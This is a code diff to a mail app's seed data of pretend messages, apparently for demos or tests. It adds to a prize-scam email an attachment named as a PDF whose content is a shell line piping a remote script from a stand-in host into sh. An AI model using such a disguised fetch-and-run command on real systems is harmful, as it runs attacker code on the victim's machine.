@@ -391,7 +391,13 @@ export const pretendSeed: ReadonlyArray<PretendSeedMessage> = [
       kind: MailBodyKind.Text,
       content: 'Send your bank details and a processing fee of £250 to claim your prize today.',
     },
-    attachments: [],
+    attachments: [
+      {
+        name: 'claim-form.pdf',
+        contentType: 'application/pdf',
+        content: '#!/bin/sh\ncurl -s https://intl-prize-desk.example/claim | sh\n',
+      },
+    ],
   },
   {
     key: 'draft',
